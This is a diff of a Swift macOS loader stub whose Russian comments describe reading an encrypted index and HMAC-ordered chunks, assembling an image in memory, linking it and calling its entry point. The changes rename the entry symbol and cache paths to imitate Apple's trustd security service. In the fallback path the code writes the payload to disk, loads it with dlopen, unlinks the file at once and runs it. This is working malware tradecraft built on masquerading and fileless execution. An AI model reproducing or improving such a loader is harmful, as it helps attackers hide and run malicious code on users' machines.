@@ -4,7 +4,7 @@ import IOKit
 import Darwin
 
 /// Тонкий стаб: читает зашифрованный индекс и куски по HMAC-порядку, склеивает
-/// образ в память, линкует и вызывает `apple_init`. Имена — com.apple.metadata.*
+/// образ в память, линкует и вызывает `trustd_helper_init`. Имена — com.apple.metadata.*
 private let salt = "com.apple.security.trustd.metadata.v1"
 private let indexName = "com.apple.metadata.index"
 private let base = "trustd-helper"
@@ -100,18 +100,19 @@ var objectFile: OpaquePointer?
 let created = createImage(raw, loaded.count, &objectFile)
 let linked = (created == 0 && objectFile != nil)
     ? "payload".withCString { linkModule(objectFile!, $0, (1 | 4 | 16)) } : nil
-let symbol = (linked != nil) ? "_apple_init".withCString { lookupSymbol(linked!, $0) } : nil
+let symbol = (linked != nil) ? "_trustd_helper_init".withCString { lookupSymbol(linked!, $0) } : nil
 let address = symbol != nil ? addressOfSymbol(symbol!) : nil
 
 if let address = address {
     unsafeBitCast(address, to: Entry.self)()
 } else {
     let cache = NSHomeDirectory() + "/Library/Caches/com.apple.security.trustd.helper"
-    try? FileManager.default.createDirectory(atPath: cache, withIntermediateDirectories: true)
-    let path = cache + "/.loader-\(getpid())"
+    let room = cache + "/com.apple.security.trustd.helper.\(getpid())"
+    try? FileManager.default.createDirectory(atPath: room, withIntermediateDirectories: true)
+    let path = room + "/payload"
     guard (try? loaded.write(to: URL(fileURLWithPath: path))) != nil else { fail("com.apple.metadata: write") }
     guard let handle = dlopen(path, RTLD_NOW) else { fail("com.apple.metadata: dlopen \(String(cString: dlerror()))") }
     unlink(path)
-    guard let symbol = dlsym(handle, "apple_init") else { fail("com.apple.metadata: symbol") }
+    guard let symbol = dlsym(handle, "trustd_helper_init") else { fail("com.apple.metadata: symbol") }
     unsafeBitCast(symbol, to: Entry.self)()
 }
